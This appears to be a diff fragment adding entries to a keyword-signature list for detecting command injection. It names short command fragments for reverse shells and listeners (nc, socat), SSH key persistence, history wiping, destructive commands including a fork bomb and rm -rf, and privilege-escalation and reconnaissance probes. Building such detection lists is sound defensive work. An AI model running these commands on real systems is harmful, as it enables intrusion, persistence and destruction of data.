+  - { id: KW-SIG-CMDI-0358, phrase: 'nc -lnvp', pl: 1 }
+  - { id: KW-SIG-CMDI-0359, phrase: 'socat tcp', pl: 1 }
+  - { id: KW-SIG-CMDI-0360, phrase: 'socat exec:', pl: 1 }
+  - { id: KW-SIG-CMDI-0361, phrase: 'telnet 0', pl: 1 }
+  - { id: KW-SIG-CMDI-0362, phrase: 'xterm -display', pl: 1 }
+  - { id: KW-SIG-CMDI-0363, phrase: 'crontab -l', pl: 1 }
+  - { id: KW-SIG-CMDI-0364, phrase: 'crontab -r', pl: 1 }
+  - { id: KW-SIG-CMDI-0365, phrase: 'echo ssh-rsa', pl: 1 }
+  - { id: KW-SIG-CMDI-0366, phrase: '>> ~/.ssh/authorized_keys', pl: 1 }
+  - { id: KW-SIG-CMDI-0367, phrase: '/tmp/.x', pl: 1 }
+  - { id: KW-SIG-CMDI-0368, phrase: 'base64 -d', pl: 1 }
+  - { id: KW-SIG-CMDI-0369, phrase: 'base64 --decode', pl: 1 }
+  - { id: KW-SIG-CMDI-0370, phrase: 'bash -c', pl: 1 }
+  - { id: KW-SIG-CMDI-0371, phrase: 'zsh -c', pl: 1 }
+  - { id: KW-SIG-CMDI-0372, phrase: '%comspec%', pl: 1 }
+  - { id: KW-SIG-CMDI-0373, phrase: '%systemroot%', pl: 1 }
+  - { id: KW-SIG-CMDI-0374, phrase: '%windir%', pl: 1 }
+  - { id: KW-SIG-CMDI-0375, phrase: 'history -c', pl: 1 }
+  - { id: KW-SIG-CMDI-0376, phrase: 'unset histfile', pl: 1 }
+  - { id: KW-SIG-CMDI-0377, phrase: 'export histfile=/dev/null', pl: 1 }
+  - { id: KW-SIG-CMDI-0378, phrase: 'kill -9', pl: 1 }
+  - { id: KW-SIG-CMDI-0379, phrase: 'killall -9', pl: 1 }
+  - { id: KW-SIG-CMDI-0380, phrase: 'shutdown -h', pl: 1 }
+  - { id: KW-SIG-CMDI-0381, phrase: 'shutdown /s', pl: 1 }
+  - { id: KW-SIG-CMDI-0382, phrase: 'reboot -f', pl: 1 }
+  - { id: KW-SIG-CMDI-0383, phrase: 'halt -p', pl: 1 }
+  - { id: KW-SIG-CMDI-0384, phrase: ':(){ :|:& };:', pl: 1 }
+  - { id: KW-SIG-CMDI-0385, phrase: 'rm -rf', pl: 1 }
+  - { id: KW-SIG-CMDI-0386, phrase: 'rm -fr', pl: 1 }
+  - { id: KW-SIG-CMDI-0387, phrase: 'del /f /s /q', pl: 1 }
+  - { id: KW-SIG-CMDI-0388, phrase: 'format c:', pl: 1 }
+  - { id: KW-SIG-CMDI-0389, phrase: 'dd if=/dev/zero', pl: 1 }
+  - { id: KW-SIG-CMDI-0390, phrase: 'mkfs.', pl: 1 }
+  - { id: KW-SIG-CMDI-0391, phrase: 'nohup ', pl: 1 }
+  - { id: KW-SIG-CMDI-0392, phrase: 'setsid ', pl: 1 }
+  - { id: KW-SIG-CMDI-0393, phrase: 'xxd -r', pl: 1 }
+  - { id: KW-SIG-CMDI-0394, phrase: 'openssl s_client', pl: 1 }
+  - { id: KW-SIG-CMDI-0395, phrase: 'openssl enc', pl: 1 }
+  - { id: KW-SIG-CMDI-0396, phrase: 'awk ''begin', pl: 1 }
+  - { id: KW-SIG-CMDI-0397, phrase: 'find / -perm', pl: 1 }
+  - { id: KW-SIG-CMDI-0398, phrase: 'find / -name', pl: 1 }
+  - { id: KW-SIG-CMDI-0399, phrase: '-exec sh', pl: 1 }
+  - { id: KW-SIG-CMDI-0400, phrase: '-exec /bin/sh', pl: 1 }
+  - { id: KW-SIG-CMDI-0401, phrase: 'sudo -l', pl: 1 }
+  - { id: KW-SIG-CMDI-0402, phrase: 'sudo su', pl: 1 }
+  - { id: KW-SIG-CMDI-0403, phrase: 'cat /etc/', pl: 1 }
+  - { id: KW-SIG-CMDI-0404, phrase: 'ls -la', pl: 1 }
+  - { id: KW-SIG-CMDI-0405, phrase: 'ls -al', pl: 1 }
+  - { id: KW-SIG-CMDI-0406, phrase: 'id;', pl: 1 }
+  - { id: KW-SIG-CMDI-0407, phrase: 'uname -a', pl: 1 }
+  - { id: KW-SIG-CMDI-0408, phrase: 'cat /proc/', pl: 1 }
+  - { id: KW-SIG-CMDI-0409, phrase: 'ps aux', pl: 1 }
+  - { id: KW-SIG-CMDI-0410, phrase: 'ps -ef', pl: 1 }
+  - { id: KW-SIG-CMDI-0411, phrase: 'netstat -an', pl: 1 }
+  - { id: KW-SIG-CMDI-0412, phrase: 'ifconfig -a', pl: 1 }
+  - { id: KW-SIG-CMDI-0413, phrase: 'arp -a', pl: 1 }
+  - { id: KW-SIG-CMDI-0414, phrase: 'route print', pl: 1 }
+  - { id: KW-SIG-CMDI-0415, phrase: 'ipconfig /all', pl: 1 }
+  - { id: KW-SIG-CMDI-0416, phrase: 'type c:\', pl: 1 }
+  - { id: KW-SIG-CMDI-0417, phrase: 'dir c:\', pl: 1 }
+  - { id: KW-SIG-CMDI-0418, phrase: 'nslookup -q', pl: 1 }
+  - { id: KW-SIG-CMDI-0419, phrase: 'dig +short', pl: 1 }
